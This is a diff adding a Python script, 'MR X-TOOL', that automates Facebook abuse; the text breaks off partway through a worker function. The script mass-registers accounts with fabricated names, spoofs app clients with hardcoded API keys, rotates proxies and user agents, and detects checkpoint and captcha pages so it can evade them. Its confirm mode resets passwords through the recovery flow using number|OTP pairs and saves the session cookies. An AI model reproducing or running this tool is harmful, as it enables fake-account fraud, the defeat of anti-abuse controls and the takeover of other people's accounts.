@@ -1,0 +1,1567 @@
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+
+import os
+import sys
+import time
+import random
+import threading
+import subprocess
+import hashlib
+import json
+from datetime import datetime, timedelta
+
+# ─────────────────────────────────────────
+#  AUTO INSTALL
+# ─────────────────────────────────────────
+def install_deps():
+    for pkg in ["requests","colorama","fake_useragent"]:
+        try:
+            __import__(pkg.replace("-","_"))
+        except ImportError:
+            print(f"[*] Installing {pkg}...")
+            subprocess.run([sys.executable,"-m","pip","install",pkg,"-q"])
+
+install_deps()
+
+import requests
+import colorama
+from colorama import Fore, Style
+
+try:
+    from fake_useragent import UserAgent
+    UA = UserAgent()
+    HAS_UA = True
+except:
+    HAS_UA = False
+
+colorama.init(autoreset=True)
+
+R  = Fore.RED    + Style.BRIGHT
+G  = Fore.GREEN  + Style.BRIGHT
+B  = Fore.BLUE   + Style.BRIGHT
+Y  = Fore.YELLOW + Style.BRIGHT
+M  = Fore.MAGENTA+ Style.BRIGHT
+C  = Fore.CYAN   + Style.BRIGHT
+W  = Fore.WHITE  + Style.BRIGHT
+RE = Style.RESET_ALL
+
+# ─────────────────────────────────────────
+#  BANNER
+# ─────────────────────────────────────────
+def banner():
+    os.system("clear")
+    # big cyan block-letter "MR X-TOOL"
+    print(f"""
+{C}███╗   ███╗██████╗      ██╗  ██╗      ████████╗ ██████╗  ██████╗ ██╗{RE}
+{C}████╗ ████║██╔══██╗     ╚██╗██╔╝         ██╔══╝██╔═══██╗██╔═══██╗██║{RE}
+{C}██╔████╔██║██████╔╝      ╚███╔╝  █████╗  ██║   ██║   ██║██║   ██║██║{RE}
+{C}██║╚██╔╝██║██╔══██╗      ██╔██╗  ╚════╝  ██║   ██║   ██║██║   ██║██║{RE}
+{C}██║ ╚═╝ ██║██║  ██║     ██╔╝ ██╗         ██║   ╚██████╔╝╚██████╔╝███████╗{RE}
+{C}╚═╝     ╚═╝╚═╝  ╚═╝     ╚═╝  ╚═╝         ╚═╝    ╚═════╝  ╚═════╝ ╚══════╝{RE}
+""")
+    # info rows — [+] prefix
+    print(f"{G}[+]{RE} Owner    : {C}MR X-TOOL  {Y}(tg: @deveyasin11){RE}")
+    print(f"{G}[+]{RE} Status   : {M}Premium{RE}")
+    print(f"{G}[+]{RE} Version  : {W}v-3.0.0{RE}")
+    print(f"{G}[+]{RE} Category : {Y}Professional Automation Toolkit.{RE}")
+    print()
+
+# ─────────────────────────────────────────
+#  GLOBAL STATE
+# ─────────────────────────────────────────
+state = {
+    "numbers"        : [],
+    "number_file"    : "",
+    "create_pass"    : "",
+    "browser"        : "fb4a",
+    "browser_ua"     : "chrome",
+    "fb_link"        : "https://mbasic.facebook.com/",
+    "threads"        : 1,
+    "threads_create" : 1,
+    "threads_forgot" : 1,
+    "threads_confirm": 1,
+    "mode"           : "",
+    "country"        : "Bangladesh",
+    "anti_mode"      : 1,
+    "proxies"        : [],
+    "proxy_index"    : 0,
+    "otp_resend"     : 0,
+    "confirm_pass"   : "",
+    "success"        : 0,
+    "failed"         : 0,
+    "skipped"        : 0,
+    "lock"           : threading.Lock(),
+    "log"            : [],
+    "valid_numbers"  : [],
+    "confirmed_accs" : [],
+    "ns_tool_file"   : "",
+    "confirm_file"   : "",
+    "created_file"   : "",
+}
+
+# ─────────────────────────────────────────
+#  BROWSER USER AGENTS
+# ─────────────────────────────────────────
+BROWSER_UAS = {
+    "chrome": [
+        "Mozilla/5.0 (Linux; Android 12; SM-G991B) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/114.0.0.0 Mobile Safari/537.36",
+        "Mozilla/5.0 (Linux; Android 13; Pixel 7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/114.0.0.0 Mobile Safari/537.36",
+        "Mozilla/5.0 (Linux; Android 11; Redmi Note 9) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/112.0.0.0 Mobile Safari/537.36",
+        "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/114.0.0.0 Safari/537.36",
+    ],
+    "kiwi": [
+        "Mozilla/5.0 (Linux; Android 12; SM-G991B) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/114.0.0.0 Mobile Safari/537.36 KiwiX/1.0",
+        "Mozilla/5.0 (Linux; Android 11; Redmi Note 10) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/112.0.0.0 Mobile Safari/537.36 KiwiX/1.0",
+        "Mozilla/5.0 (Linux; Android 10; SM-A515F) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/110.0.0.0 Mobile Safari/537.36 KiwiX/1.0",
+    ],
+    "opera": [
+        "Mozilla/5.0 (Linux; Android 12; SM-G991B) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/112.0.0.0 Mobile Safari/537.36 OPR/72.3.3767.69273",
+        "Mozilla/5.0 (Linux; Android 11; Redmi Note 9) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/109.0.0.0 Mobile Safari/537.36 OPR/70.0.3728.71684",
+        "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/113.0.0.0 Safari/537.36 OPR/99.0.0.0",
+    ],
+    "safari": [
+        "Mozilla/5.0 (iPhone; CPU iPhone OS 16_5 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/16.5 Mobile/15E148 Safari/604.1",
+        "Mozilla/5.0 (iPhone; CPU iPhone OS 15_6 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/15.6 Mobile/15E148 Safari/604.1",
+        "Mozilla/5.0 (Macintosh; Intel Mac OS X 13_4) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/16.5 Safari/605.1.15",
+    ],
+    "via": [
+        "Mozilla/5.0 (Linux; Android 12; SM-G991B) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/100.0.4896.127 Mobile Safari/537.36 ViaX/4.3.6",
+        "Mozilla/5.0 (Linux; Android 10; Redmi Note 8) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/98.0.4758.101 Mobile Safari/537.36 ViaX/4.3.5",
+        "Mozilla/5.0 (Linux; Android 9; SM-J730G) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/95.0.4638.74 Mobile Safari/537.36 ViaX/4.2.1",
+    ],
+    "samsung": [
+        "Mozilla/5.0 (Linux; Android 12; SM-G991B) AppleWebKit/537.36 (KHTML, like Gecko) SamsungBrowser/21.0 Chrome/110.0.5481.154 Mobile Safari/537.36",
+        "Mozilla/5.0 (Linux; Android 11; SM-A325F) AppleWebKit/537.36 (KHTML, like Gecko) SamsungBrowser/18.0 Chrome/100.0.4896.127 Mobile Safari/537.36",
+        "Mozilla/5.0 (Linux; Android 10; SM-A505F) AppleWebKit/537.36 (KHTML, like Gecko) SamsungBrowser/13.0 Chrome/83.0.4103.106 Mobile Safari/537.36",
+    ],
+    "duckduckgo": [
+        "Mozilla/5.0 (Linux; Android 12; SM-G991B) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/114.0.0.0 Mobile Safari/537.36 DuckDuckGo/5",
+        "Mozilla/5.0 (Linux; Android 11; Pixel 5) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/112.0.0.0 Mobile Safari/537.36 DuckDuckGo/5",
+        "Mozilla/5.0 (iPhone; CPU iPhone OS 16_0 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/16.0 Mobile/15E148 DuckDuckGo/7 Safari/604.1",
+    ],
+}
+
+ACCEPT_LANGS = ["en-US,en;q=0.9","en-GB,en;q=0.8","en-US,en;q=0.9,bn;q=0.8","en;q=0.9"]
+
+def get_ua():
+    if HAS_UA:
+        try: return UA.random
+        except: pass
+    # pick from selected browser UA pool
+    bua = state.get("browser_ua", "chrome")
+    pool = BROWSER_UAS.get(bua, BROWSER_UAS["chrome"])
+    return random.choice(pool)
+
+def build_headers(mode=1):
+    base = {
+        "User-Agent"     : get_ua(),
+        "Accept-Language": random.choice(ACCEPT_LANGS),
+        "Content-Type"   : "application/x-www-form-urlencoded",
+    }
+    if mode >= 2:
+        base["Accept"]                  = "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8"
+        base["Accept-Encoding"]         = "gzip, deflate, br"
+        base["Connection"]              = "keep-alive"
+        base["Upgrade-Insecure-Requests"] = "1"
+    if mode >= 3:
+        base["Cache-Control"] = random.choice(["no-cache","max-age=0"])
+        base["Sec-Fetch-Dest"] = "document"
+        base["Sec-Fetch-Mode"] = "navigate"
+        base["Sec-Fetch-Site"] = random.choice(["none","same-origin"])
+        base["DNT"] = "1"
+    return base
+
+# ─────────────────────────────────────────
+#  DELAY
+# ─────────────────────────────────────────
+def smart_delay(mode=1):
+    if   mode == 1: time.sleep(random.uniform(1.5, 3.5))
+    elif mode == 2: time.sleep(random.uniform(2.0, 5.0))
+    else:           time.sleep(random.uniform(3.0, 7.0))
+
+# ─────────────────────────────────────────
+#  PROXY
+# ─────────────────────────────────────────
+def load_proxies_from_file(path):
+    if not os.path.exists(path):
+        log_fail(f"Proxy file not found: {path}"); return []
+    with open(path,"r") as f:
+        lines = [l.strip() for l in f if l.strip()]
+    proxies = []
+    for line in lines:
+        p = line if line.startswith("http") else f"http://{line}"
+        proxies.append({"http":p,"https":p})
+    log_info(f"Loaded {len(proxies)} proxies"); return proxies
+
+def fetch_free_proxies():
+    log_info("Fetching free proxies...")
+    proxies = []
+    try:
+        r = requests.get("https://raw.githubusercontent.com/TheSpeedX/PROXY-List/master/http.txt",timeout=10)
+        for line in r.text.strip().split("\n")[:50]:
+            line = line.strip()
+            if line: proxies.append({"http":f"http://{line}","https":f"http://{line}"})
+        log_info(f"Fetched {len(proxies)} proxies")
+    except Exception as e:
+        log_warn(f"Free proxy fetch failed: {e}")
+    return proxies
+
+def get_next_proxy():
+    with state["lock"]:
+        if not state["proxies"]: return None
+        idx = state["proxy_index"] % len(state["proxies"])
+        state["proxy_index"] += 1
+        return state["proxies"][idx]
+
+def make_session():
+    sess  = requests.Session()
+    proxy = get_next_proxy()
+    if proxy: sess.proxies.update(proxy)
+    return sess
+
+# ─────────────────────────────────────────
+#  BLOCK DETECTION
+# ─────────────────────────────────────────
+BLOCK_SIGNALS = ["checkpoint","captcha","suspicious","unusual activity",
+                 "temporarily blocked","rate limit","too many requests",
+                 "verify your identity","security check"]
+
+def is_blocked(text):
+    t = text.lower()
+    return any(s in t for s in BLOCK_SIGNALS)
+
+# ─────────────────────────────────────────
+#  SAFE HTTP
+# ─────────────────────────────────────────
+def safe_get(url, headers, sess=None, retries=3):
+    for attempt in range(retries):
+        try:
+            s = sess or make_session()
+            r = s.get(url, headers=headers, timeout=15, allow_redirects=True)
+            if is_blocked(r.text):
+                log_warn(f"Block on GET attempt {attempt+1} — waiting...")
+                time.sleep(random.uniform(5,12)); continue
+            return r, s
+        except Exception as e:
+            log_warn(f"GET attempt {attempt+1} failed: {e}")
+            time.sleep(random.uniform(2,5))
+    return None, None
+
+def safe_post(url, data, headers, sess, retries=3):
+    for attempt in range(retries):
+        try:
+            r = sess.post(url, data=data, headers=headers, timeout=15, allow_redirects=True)
+            if is_blocked(r.text):
+                log_warn(f"Block on POST attempt {attempt+1} — waiting...")
+                time.sleep(random.uniform(5,12)); continue
+            return r
+        except Exception as e:
+            log_warn(f"POST attempt {attempt+1} failed: {e}")
+            time.sleep(random.uniform(2,5))
+    return None
+
+# ─────────────────────────────────────────
+#  TOKEN EXTRACTOR
+# ─────────────────────────────────────────
+def extract_token(content, key):
+    try:
+        start = content.index(f'name="{key}"')
+        vs    = content.index('value="', start) + 7
+        ve    = content.index('"', vs)
+        return content[vs:ve]
+    except:
+        return ""
+
+def extract_cookies(sess):
+    try:
+        return "; ".join([f"{c.name}={c.value}" for c in sess.cookies])
+    except:
+        return ""
+
+# ─────────────────────────────────────────
+#  LOGGING
+# ─────────────────────────────────────────
+def log(msg, color=W):
+    ts   = datetime.now().strftime("%H:%M:%S")
+    line = f"{C}[{ts}]{RE} {color}{msg}{RE}"
+    print(line)
+    with state["lock"]:
+        state["log"].append(f"[{ts}] {msg}")
+
+def log_success(msg): log(f"✅ {msg}", G)
+def log_fail(msg):    log(f"❌ {msg}", R)
+def log_info(msg):    log(f"ℹ️  {msg}", C)
+def log_warn(msg):    log(f"⚠️  {msg}", Y)
+
+# ─────────────────────────────────────────
+#  NAME / DOB
+# ─────────────────────────────────────────
+NAMES = {
+    "BD": {"first":["Rahim","Karim","Hasan","Farhan","Nabil","Shakib","Sabbir","Rafi","Siam","Limon","Rasel","Sujon","Rony","Jahid","Mizan"],"last":["Rahman","Islam","Ahmed","Khan","Hossain","Uddin","Haque","Alam","Chowdhury","Mia"]},
+    "IN": {"first":["Rahul","Amit","Vikas","Suresh","Rajesh","Arun","Deepak","Manoj","Sanjay","Vijay"],"last":["Sharma","Verma","Singh","Kumar","Gupta","Mishra","Pandey","Joshi","Agarwal","Yadav"]},
+    "AR": {"first":["Mohammed","Ahmad","Ali","Omar","Khalid","Yusuf","Hassan","Ibrahim","Mustafa","Abdullah"],"last":["Al-Rashid","Al-Hassan","Al-Omar","Mansour","Qureshi","Nasser","Hamdan","Zayed","Al-Ahmed","Al-Khalid"]},
+    "EN": {"first":["James","John","Robert","Michael","William","David","Richard","Joseph","Thomas","Charles"],"last":["Smith","Johnson","Williams","Brown","Jones","Davis","Miller","Wilson","Moore","Taylor"]},
+    "RU": {"first":["Aleksandr","Dmitri","Sergei","Mikhail","Ivan","Nikolai","Vladimir","Andrei","Pavel","Alexei"],"last":["Ivanov","Petrov","Sidorov","Volkov","Kozlov","Novikov","Morozov","Sokolov","Lebedev","Popov"]},
+    "CN": {"first":["Wei","Fang","Ming","Jian","Lei","Hao","Tao","Jun","Peng","Bo"],"last":["Wang","Li","Zhang","Liu","Chen","Yang","Huang","Zhao","Wu","Zhou"]},
+    "ES": {"first":["Carlos","Miguel","Juan","Luis","Jose","Pedro","Antonio","Francisco","Manuel","Jorge"],"last":["Garcia","Martinez","Lopez","Sanchez","Rodriguez","Gonzalez","Perez","Hernandez","Ramirez","Torres"]},
+    "AF": {"first":["Musa","Ibrahim","Usman","Abubakar","Yusuf","Suleiman","Idris","Garba","Aliyu","Hamza"],"last":["Musa","Bello","Danladi","Tanko","Garba","Sani","Umar","Yaro","Yakubu","Abdullahi"]},
+}
+COUNTRY_REGION = {
+    "Bangladesh":"+880","India":"+91","Pakistan":"+92","Nepal":"+977","Sri Lanka":"+94",
+    "Saudi Arabia":"+966","UAE":"+971","Kuwait":"+965","Qatar":"+974","Bahrain":"+973",
+    "Oman":"+968","Jordan":"+962","Lebanon":"+961","Syria":"+963","Iraq":"+964",
+    "Yemen":"+967","Egypt":"+20","Libya":"+218","Tunisia":"+216","Algeria":"+213",
+    "Morocco":"+212","Palestine":"+970","Iran":"+98","Turkey":"+90",
+    "Russia":"+7","Ukraine":"+380","France":"+33","Germany":"+49",
+    "UK":"+44","USA":"+1","Canada":"+1","Australia":"+61",
+    "China":"+86","Japan":"+81","South Korea":"+82","Vietnam":"+84",
+    "Thailand":"+66","Malaysia":"+60","Indonesia":"+62","Philippines":"+63",
+    "Myanmar":"+95","Singapore":"+65","Nigeria":"+234","Ghana":"+233",
+    "Kenya":"+254","Ethiopia":"+251","Tanzania":"+255","Uganda":"+256",
+    "Brazil":"+55","Mexico":"+52","Colombia":"+57","Argentina":"+54",
+    "Spain":"+34","Italy":"+39","Portugal":"+351","Netherlands":"+31",
+}
+COUNTRY_NAME_MAP = {
+    "Bangladesh":"BD","India":"IN","Pakistan":"IN","Nepal":"BD","Sri Lanka":"BD",
+    "Saudi Arabia":"AR","UAE":"AR","Kuwait":"AR","Qatar":"AR","Bahrain":"AR",
+    "Oman":"AR","Jordan":"AR","Lebanon":"AR","Syria":"AR","Iraq":"AR",
+    "Yemen":"AR","Egypt":"AR","Libya":"AR","Tunisia":"AR","Algeria":"AR",
+    "Morocco":"AR","Palestine":"AR","Iran":"AR","Turkey":"AR",
+    "Russia":"RU","Ukraine":"RU","China":"CN",
+    "Spain":"ES","Italy":"ES","Portugal":"ES","Brazil":"ES","Mexico":"ES","Colombia":"ES","Argentina":"ES",
+}
+AFRICAN = ["Nigeria","Ghana","Kenya","Ethiopia","Tanzania","Uganda"]
+
+def get_name_key(country):
+    if country in COUNTRY_NAME_MAP: return COUNTRY_NAME_MAP[country]
+    if country in AFRICAN: return "AF"
+    return "EN"
+
+def gen_name(country):
+    pool = NAMES.get(get_name_key(country), NAMES["EN"])
+    return random.choice(pool["first"]), random.choice(pool["last"])
+
+def gen_dob():
+    return random.randint(1,28), random.randint(1,12), random.randint(1985,2000)
+
+# ─────────────────────────────────────────
+#  NUMBER / CONFIRM FILE LOADERS
+# ─────────────────────────────────────────
+def load_numbers(path):
+    if not os.path.exists(path):
+        log_fail(f"File not found: {path}"); return []
+    with open(path,"r") as f:
+        nums = [l.strip() for l in f if l.strip()]
+    log_info(f"Loaded {len(nums)} numbers from {path}")
+    return nums
+
+def load_confirm_file(path):
+    """Load number|otp pairs from file."""
+    if not os.path.exists(path):
+        log_fail(f"File not found: {path}"); return []
+    pairs = []
+    with open(path,"r") as f:
+        for line in f:
+            line = line.strip()
+            if "|" in line:
+                parts = line.split("|",1)
+                pairs.append((parts[0].strip(), parts[1].strip()))
+    log_info(f"Loaded {len(pairs)} number|otp pairs")
+    return pairs
+
+# ─────────────────────────────────────────
+#  ENDPOINTS
+# ─────────────────────────────────────────
+def get_reg_url():
+    bmode = state["browser"]
+    # FB4A — Android app API
+    if bmode == "fb4a"    : return "https://b-api.facebook.com/method/user.register"
+    # Orca (Messenger)
+    if bmode == "orca"    : return "https://b-api.facebook.com/method/user.register"
+    # FB Lite (EMA)
+    if bmode == "fblite"  : return "https://b-graph.facebook.com/user/register"
+    # iOS Facebook
+    if bmode == "ios"     : return "https://api.facebook.com/method/user.register"
+    # web fallbacks
+    if bmode == "mbasic"  : return "https://mbasic.facebook.com/reg/"
+    if bmode == "mobile"  : return "https://m.facebook.com/r.php"
+    if bmode == "desktop" : return "https://www.facebook.com/r.php"
+    return state.get("fb_link","https://mbasic.facebook.com/reg/")
+
+def get_recover_url():
+    bmode = state["browser"]
+    if bmode in ("fb4a","orca","fblite","ios"):
+        return "https://mbasic.facebook.com/login/identify/?ctx=recover"
+    if bmode == "mbasic"  : return "https://mbasic.facebook.com/login/identify/?ctx=recover"
+    if bmode == "mobile"  : return "https://m.facebook.com/login/identify/?ctx=recover"
+    if bmode == "desktop" : return "https://www.facebook.com/login/identify/?ctx=recover"
+    return "https://mbasic.facebook.com/login/identify/?ctx=recover"
+
+# ── App-specific API headers ──
+APP_CONFIGS = {
+    "fb4a"  : {
+        "api_key"       : "882a8490361da98702bf97a021ddc14d",
+        "client_country": "US",
+        "fb_api_caller_class": "com.facebook.registration.RegistrationController",
+        "User-Agent"    : "Dalvik/2.1.0 (Linux; U; Android 12; SM-G991B Build/SP1A.210812.016) [FBAN/FB4A;FBAV/397.0.0.22.98;FBBV/437474706]",
+        "X-FB-HTTP-Engine": "Liger",
+        "X-FB-Client-IP" : "True",
+        "X-FB-Server-Cluster": "True",
+    },
+    "orca"  : {
+        "api_key"       : "256002347743983",
+        "User-Agent"    : "Dalvik/2.1.0 (Linux; U; Android 12) [FBAN/Orca-Android;FBAV/393.0.0.0.102]",
+        "X-FB-HTTP-Engine": "Liger",
+    },
+    "fblite": {
+        "api_key"       : "184484189922",
+        "User-Agent"    : "Dalvik/2.1.0 (Linux; U; Android 10; EMA 341.0.0.9.117)",
+        "X-FB-HTTP-Engine": "Liger",
+    },
+    "ios"   : {
+        "api_key"       : "6628568379",
+        "User-Agent"    : "FBiOS/397.0.0.37.106 CFNetwork/1240.0.4 Darwin/20.6.0",
+        "X-FB-HTTP-Engine": "Liger",
+    },
+}
+
+def build_app_headers(mode=1):
+    bmode  = state["browser"]
+    cfg    = APP_CONFIGS.get(bmode, {})
+    base   = build_headers(mode)
+    base.update({k: v for k, v in cfg.items() if k not in ("api_key","client_country","fb_api_caller_class")})
+    return base
+
+# ─────────────────────────────────────────
+#  FB ACCOUNT CHECK
+# ─────────────────────────────────────────
+def check_fb_account(number):
+    headers  = build_headers(state["anti_mode"])
+    url      = get_recover_url()
+    r, sess  = safe_get(url, headers)
+    if not r: return None
+    lsd      = extract_token(r.text,"lsd")
+    payload  = {"lsd":lsd,"email":number,"did_submit":"1"}
+    r2       = safe_post(url, payload, headers, sess)
+    if not r2: return None
+    content  = r2.text.lower()
+    if any(x in content for x in ["your account","reset your password","send code","we found your account","recovery"]):
+        return True
+    return False
+
+# ─────────────────────────────────────────
+#  SAVE CREATED ACCOUNT
+# ─────────────────────────────────────────
+def _save_created(number, password, fname, lname):
+    """Save number|password to created accounts file."""
+    line = f"{number}|{password}|{fname} {lname}"
+    with state["lock"]:
+        cf = state.get("created_file","")
+        if cf:
+            with open(cf,"a") as f:
+                f.write(line + "\n")
+    print(f"{G}  ┌──────────────────────────────────────┐{RE}")
+    print(f"{G}  │  📱 {number:<20}              │{RE}")
+    print(f"{G}  │  🔑 {password:<20}              │{RE}")
+    print(f"{G}  │  👤 {fname} {lname:<18}         │{RE}")
+    print(f"{G}  └──────────────────────────────────────┘{RE}")
+
+# ─────────────────────────────────────────
+#  FB CREATE ACCOUNT (with OTP resend)
+# ─────────────────────────────────────────
+def fb_create_account(number, country):
+    fname, lname = gen_name(country)
+    day, month, year = gen_dob()
+    gender   = random.choice(["1","2"])
+    headers  = build_headers(state["anti_mode"])
+    url      = get_reg_url()
+
+    r, sess = safe_get(url, headers)
+    if not r: return "failed","",""
+
+    content      = r.text
+    lsd          = extract_token(content,"lsd")
+    jazoest      = extract_token(content,"jazoest")
+    reg_instance = extract_token(content,"reg_instance")
+
+    if not lsd:
+        log_warn(f"{number} → lsd missing — retrying")
+        r, sess = safe_get(url, headers)
+        if r: lsd = extract_token(r.text,"lsd")
+
+    # Use configured password or generate random one
+    create_pass = state.get("create_pass","")
+    if not create_pass:
+        create_pass = "".join(random.choices("abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789@#$", k=12))
+
+    payload = {
+        "lsd"           : lsd,
+        "jazoest"       : jazoest,
+        "reg_instance"  : reg_instance,
+        "firstname"     : fname,
+        "lastname"      : lname,
+        "reg_phone"     : number,
+        "reg_passwd"    : create_pass,
+        "birthday_day"  : str(day),
+        "birthday_month": str(month),
+        "birthday_year" : str(year),
+        "sex"           : gender,
+        "submit"        : "Sign Up"
+    }
+
+    r2 = safe_post(url, payload, headers, sess)
+    if not r2: return "failed", fname, lname
+
+    resp = r2.text.lower()
+
+    if any(x in resp for x in ["confirm your number","enter the code","we sent","verification"]):
+        log_success(f"{number} → OTP sent! [{fname} {lname}] | Pass: {create_pass}")
+
+        # ── SAVE number|password ──
+        _save_created(number, create_pass, fname, lname)
+
+        # ── OTP RESEND ──
+        resend_count = state.get("otp_resend", 0)
+        for i in range(resend_count):
+            smart_delay(1)
+            resend_url = "https://mbasic.facebook.com/reg/submit/"
+            resend_payload = {"lsd": lsd, "reg_phone": number, "resend": "1"}
+            rr = safe_post(resend_url, resend_payload, headers, sess)
+            if rr:
+                log_info(f"{number} → Resend OTP ({i+1}/{resend_count})")
+            else:
+                log_warn(f"{number} → Resend {i+1} failed")
+
+        return "otp_required", fname, lname
+
+    if any(x in resp for x in ["already registered","phone number you entered","already have"]):
+        log_warn(f"{number} → Already registered")
+        return "exists", fname, lname
+
+    if any(x in resp for x in ["welcome","home","newsfeed","feed"]):
+        log_success(f"{number} → Account created! [{fname} {lname}] | Pass: {create_pass}")
+        _save_created(number, create_pass, fname, lname)
+        return "success", fname, lname
+
+    log_fail(f"{number} → Unknown response")
+    return "failed", fname, lname
+
+# ─────────────────────────────────────────
+#  FB FORGOT PASSWORD
+# ─────────────────────────────────────────
+def fb_forgot_password(number):
+    headers  = build_headers(state["anti_mode"])
+    url      = get_recover_url()
+    r, sess  = safe_get(url, headers)
+    if not r: return "failed"
+
+    lsd     = extract_token(r.text,"lsd")
+    payload = {"lsd":lsd,"email":number,"did_submit":"Search"}
+    r2      = safe_post(url, payload, headers, sess)
+    if not r2: return "failed"
+
+    resp = r2.text.lower()
+    if any(x in resp for x in ["send code","send sms","your account","we found"]):
+        log_success(f"{number} → Account found! Recovery started.")
+        return "found"
+    if any(x in resp for x in ["no account","couldn't find","not found"]):
+        log_warn(f"{number} → No account found")
+        return "not_found"
+    log_fail(f"{number} → Unknown response")
+    return "failed"
+
+# ─────────────────────────────────────────
+#  FB ACCOUNT CONFIRM (number|otp → login → set password → save cookie)
+# ─────────────────────────────────────────
+def fb_confirm_account(number, otp, serial):
+    """
+    Flow:
+    1. Start forgot password flow with number
+    2. Submit OTP code
+    3. Set new password (from state["confirm_pass"])
+    4. Extract cookies
+    5. Save: serial|number|cookie|password
+    """
+    new_pass = state["confirm_pass"]
+    headers  = build_headers(state["anti_mode"])
+    url      = get_recover_url()
+
+    # ── STEP 1: Identify number ──
+    r, sess = safe_get(url, headers)
+    if not r:
+        log_fail(f"[#{serial}] {number} → GET failed")
+        return False
+
+    lsd     = extract_token(r.text,"lsd")
+    payload = {"lsd":lsd,"email":number,"did_submit":"Search"}
+    r2      = safe_post(url, payload, headers, sess)
+    if not r2:
+        log_fail(f"[#{serial}] {number} → Identify POST failed")
+        return False
+
+    resp2 = r2.text.lower()
+    if not any(x in resp2 for x in ["send code","send sms","your account","we found","recovery"]):
+        log_warn(f"[#{serial}] {number} → Account not found on forgot flow")
+        return False
+
+    # ── STEP 2: Extract OTP submit URL / form tokens ──
+    content2 = r2.text
+    # Find the form action for OTP submission
+    try:
+        fa_start = content2.index('action="')
+        fa_end   = content2.index('"', fa_start+8)
+        form_action = content2[fa_start+8:fa_end]
+        if not form_action.startswith("http"):
+            form_action = "https://mbasic.facebook.com" + form_action
+    except:
+        form_action = "https://mbasic.facebook.com/recover/code/"
+
+    lsd2    = extract_token(content2,"lsd")
+    uid     = extract_token(content2,"uid") or extract_token(content2,"u")
+    n_tok   = extract_token(content2,"n")
+
+    otp_payload = {
+        "lsd"       : lsd2,
+        "uid"       : uid,
+        "n"         : n_tok,
+        "code"      : otp,
+        "did_submit": "Submit Code",
+    }
+
+    smart_delay(1)
+    r3 = safe_post(form_action, otp_payload, headers, sess)
+    if not r3:
+        log_fail(f"[#{serial}] {number} → OTP submit failed")
+        return False
+
+    resp3 = r3.text.lower()
+    if any(x in resp3 for x in ["incorrect","invalid","wrong","expired","try again"]):
+        log_fail(f"[#{serial}] {number} → OTP incorrect: {otp}")
+        return False
+
+    # ── STEP 3: Set new password ──
+    content3 = r3.text
+    try:
+        fa2_start = content3.index('action="')
+        fa2_end   = content3.index('"', fa2_start+8)
+        pass_action = content3[fa2_start+8:fa2_end]
+        if not pass_action.startswith("http"):
+            pass_action = "https://mbasic.facebook.com" + pass_action
+    except:
+        pass_action = "https://mbasic.facebook.com/recover/password/"
+
+    lsd3    = extract_token(content3,"lsd")
+    uid3    = extract_token(content3,"uid") or uid
+    n3      = extract_token(content3,"n")
+
+    pass_payload = {
+        "lsd"            : lsd3,
+        "uid"            : uid3,
+        "n"              : n3,
+        "password_new"   : new_pass,
+        "password_confirm": new_pass,
+        "did_submit"     : "Save",
+    }
+
+    smart_delay(1)
+    r4 = safe_post(pass_action, pass_payload, headers, sess)
+    if not r4:
+        log_fail(f"[#{serial}] {number} → Password set failed")
+        return False
+
+    resp4 = r4.text.lower()
+
+    # ── STEP 4: Extract cookies ──
+    cookie_str = extract_cookies(sess)
+
+    # Determine success
+    success = any(x in resp4 for x in ["home","newsfeed","welcome","logged in","feed","timeline"])
+
+    if success or cookie_str:
+        log_success(f"[#{serial}] {number} → ✅ Confirmed! Cookie extracted.")
+
+        line = f"{serial}|{number}|{cookie_str}|{new_pass}"
+
+        with state["lock"]:
+            state["success"]          += 1
+            state["confirmed_accs"].append(line)
+            cf = state.get("confirm_file","")
+            if cf:
+                with open(cf,"a") as f:
+                    f.write(line + "\n")
+
+        print(f"{G}  ╔═══════════════════════════════════════╗{RE}")
+        print(f"{G}  ║ ✅ #{serial:<4} {number:<20}       ║{RE}")
+        print(f"{G}  ║ 🍪 Cookie: {cookie_str[:30]+'...' if len(cookie_str)>30 else cookie_str:<30}║{RE}")
+        print(f"{G}  ╚═══════════════════════════════════════╝{RE}")
+        return True
+    else:
+        log_fail(f"[#{serial}] {number} → Password set but login unconfirmed")
+        with state["lock"]:
+            state["failed"] += 1
+        return False
+
+# ─────────────────────────────────────────
+#  WORKERS
+# ─────────────────────────────────────────
+def worker_create(numbers_chunk, country):
+    for number in numbers_chunk:
+        log_info(f"Processing: {number}")
+        has = check_fb_account(number)
+        if has is True:
+            log_warn(f"{number} → Already has account — skipping")
+            with state["lock"]: state["skipped"] += 1
+            continue
+        result, fn, ln = fb_create_account(number, country)
+        with state["lock"]:
+            if result in ("success","otp_required"): state["success"] += 1
+            else: state["failed"] += 1
+        smart_delay(state["anti_mode"])
+
+def worker_forgot(numbers_chunk):
+    for number in numbers_chunk:
+        log_info(f"Forgot: {number}")
+        result = fb_forgot_password(number)
+        with state["lock"]:
+            if result == "found"    : state["success"] += 1
+            elif result == "not_found": state["skipped"] += 1
+            else                    : state["failed"]  += 1
+        smart_delay(state["anti_mode"])
+
+def worker_auto(numbers_chunk, country):
+    for number in numbers_chunk:
+        log_info(f"Auto detect: {number}")
+        has = check_fb_account(number)
+        if has:
+            result = fb_forgot_password(number)
+            with state["lock"]:
+                if result == "found": state["success"] += 1
+                else: state["failed"] += 1
+        else:
+            result, fn, ln = fb_create_account(number, country)
+            with state["lock"]:
